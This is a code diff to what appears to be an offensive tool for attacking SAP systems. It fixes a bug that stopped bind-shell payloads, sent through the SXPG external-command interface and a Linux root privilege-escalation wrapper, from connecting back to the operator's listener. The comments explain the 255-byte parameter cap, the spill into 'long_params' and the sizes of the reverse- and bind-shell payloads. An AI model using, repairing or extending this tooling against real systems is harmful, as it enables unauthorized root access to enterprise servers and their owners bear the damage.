@@ -18209,7 +18209,18 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 # shell connects back as root to the operator's
                 # listener.
                 prog = payload.get("command", "")
-                params_str = payload.get("params", "")
+                # _generate_bind_payload / _generate_payload spill into
+                # long_params when the python -c argument exceeds 255
+                # bytes (SXPG PARAMS cap).  The bind-shell code is ~290
+                # bytes, so it ALWAYS rides long_params with params="" —
+                # reading only params here produced an empty argv tail,
+                # and the LPE wrapper dispatched a bare `python3` with
+                # no `-c '<code>'`, which forked, printed nothing, and
+                # the operator's listener timed out waiting for a
+                # connection that never came.  Reverse-shell was ~221
+                # bytes so it fit in params and masked the bug.
+                params_str = (payload.get("params", "")
+                              or payload.get("long_params", ""))
                 if not prog:
                     print(f"[-] {sid}: linuxlpe_root shell needs a "
                           f"Linux payload (command missing) - target "
@@ -18305,7 +18316,14 @@ def create_app(api: SAPMAPApi) -> Bottle:
                                 f"Source node {acc['from_sid']} not found")
                     return
 
-                params_str = payload.get("params", "")
+                # Same spill-to-long_params rule as the linuxlpe_root
+                # branch above: SXPG caps PARAMS at 255 bytes, so the
+                # bind-shell payload (~290 chars) rides long_params
+                # with params="".  Reading only params silently drops
+                # the -c argument and the remote python3 becomes a
+                # bare interpreter.
+                params_str = (payload.get("params", "")
+                              or payload.get("long_params", ""))
                 if params_str.startswith("-c "):
                     py_code = params_str[3:]
                 else:
